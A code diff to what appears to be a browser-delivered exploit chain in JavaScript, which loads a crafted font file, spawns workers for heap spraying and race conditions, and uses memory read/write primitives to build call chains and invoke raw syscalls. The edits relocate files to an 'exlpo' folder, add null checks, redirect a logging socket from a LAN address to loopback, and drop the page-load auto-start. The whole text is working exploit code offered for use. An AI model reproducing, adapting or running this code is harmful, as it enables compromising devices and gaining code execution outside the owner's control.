@@ -167,7 +167,7 @@ function run() {
     var fontAb = null;
     try {
       var fx = new XMLHttpRequest();
-      fx.open("GET", "f.ttf", false);
+      fx.open("GET", "src/exlpo/f.ttf", false);
       fx.responseType = "arraybuffer";
       fx.send();
       if (fx.response) fontAb = fx.response;
@@ -177,7 +177,7 @@ function run() {
     if (!fontAb) {
       try {
         var fy = new XMLHttpRequest();
-        fy.open("GET", "f.ttf", false);
+        fy.open("GET", "src/exlpo/f.ttf", false);
         fy.overrideMimeType("text/plain; charset=x-user-defined");
         fy.send();
         var rt = fy.responseText;
@@ -1268,9 +1268,9 @@ function run() {
                 } catch (e) {
                   plog("X1408S-G-T0ERR", String(e));
                 }
-                plog("X1408S-WORKER-SPAWN", "url=/rpc_worker.js");
+                plog("X1408S-WORKER-SPAWN", "url=src/exlpo/rpc_worker.js");
                 try {
-                  worker398 = new Worker("rpc_worker.js");
+                  worker398 = new Worker("src/exlpo/rpc_worker.js");
                 } catch (e) {
                   plog("X1408S-WSPAWNERR", String(e));
                   return;
@@ -1580,7 +1580,7 @@ function run() {
                   ];
                   for (var w2i = 0; w2i < w2pairs.length && !rig2; w2i++) {
                     try {
-                      w2 = new Worker("rpc_worker.js");
+                      w2 = new Worker("src/exlpo/rpc_worker.js");
                       keep.push(w2);
                       rpc402 = makeRpc398(w2);
                       rig2 = await makeWorkerRig(rpc402, w2, w2pairs[w2i][0], w2pairs[w2i][1], "w2_" + w2i);
@@ -1696,7 +1696,7 @@ function run() {
                     length: PARK_N
                   }).map(function (_, piw) {
                     return (async function () {
-                      var ww = new Worker("rpc_worker.js");
+                      var ww = new Worker("src/exlpo/rpc_worker.js");
                       keep.push(ww);
                       var rc = makeRpc398(ww);
                       await rc("ping");
@@ -1760,6 +1760,7 @@ function run() {
                     var targetParity = -1;
                     for (var ci = 0; ci < calls.length; ci++) {
                       var call = calls[ci];
+                      if (!call) continue;
                       if (targetParity >= 0 && ((insts.length & 1) !== targetParity)) insts.push(G.XOR);
                       for (var ai = 0; ai < call.args.length; ai++) {
                         insts.push(ag[ai]);
@@ -2098,21 +2099,26 @@ function run() {
                   for (var mbz = 0; mbz < 0x30; mbz += 8) RW.write64(MB + BigInt(mbz), 0n);
                   var SADDR = RBUF + 0x7d0n,
                     logFd = -1n;
+
+                  /*
+                    Credits: xiBryan: 
+                    connect to a closed loopback port (127.0.0.1:1) so connect()
+                    fails immediately.
+                  */
                   RW.write8(SADDR, 16);
                   RW.write8(SADDR + 1n, 2);
-                  RW.write8(SADDR + 2n, 0x07);
-                  RW.write8(SADDR + 3n, 0xc8);
-                  RW.write8(SADDR + 4n, 192);
-                  RW.write8(SADDR + 5n, 168);
+                  RW.write8(SADDR + 2n, 0x00);
+                  RW.write8(SADDR + 3n, 0x01);
+                  RW.write8(SADDR + 4n, 127);
+                  RW.write8(SADDR + 5n, 0);
                   RW.write8(SADDR + 6n, 0);
-                  RW.write8(SADDR + 7n, 111);
+                  RW.write8(SADDR + 7n, 1);
                   doSys(97, 2n, 1n, 0n, 0n, 0n, pg398++);
                   logFd = RW.read64(SCR);
                   doSys(98, logFd, SADDR, 16n, 0n, 0n, pg398++);
                   var rawConn = RW.read64(SCR);
                   plog("X1408S-LOGSOCK", "fd=0x" + logFd.toString(16) + " rv=0x" + rawConn.toString(16));
 
-                  ;
                   await wr64only(P, P + 0x800n);
                   await wr64only(P + 0x20n, 0x1357246800000002n);
                   await wr64only(P + 0x28n, 0x100000n);
@@ -2297,7 +2303,9 @@ function run() {
                       args: [fd398],
                       save: rig2.F + 0x08n
                     });
-                    for (var sw = 18; sw < 115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for (var sw = 18; sw < 115; sw++) {
+                      if (sprayCalls[sw]) raceCalls.push(sprayCalls[sw]);
+                    }
                     var TS = PAD + 0xf00n;
                     RW.write64(TS, 0n);
                     RW.write64(TS + 8n, 1000000n);
@@ -3403,27 +3411,6 @@ function run() {
     plog("X1408S-ERR", String(e));
   }
 }
-
-var __started = false;
-
-function __go() {
-  if (__started) return;
-  __started = true;
-  try {
-    var b = document.getElementById("b");
-    if (!b) return;
-    b.className = "off";
-    b.disabled = true;
-  } catch (e) { }
-  setTimeout(run, 0);
-}
-// document.getElementById("b").onclick = __go;
-// Auto-start after the output panel is ready.
-window.addEventListener("load", function () {
-  setTimeout(__go, 1200);
-}, {
-  once: true
-});
 
 
 (function () {
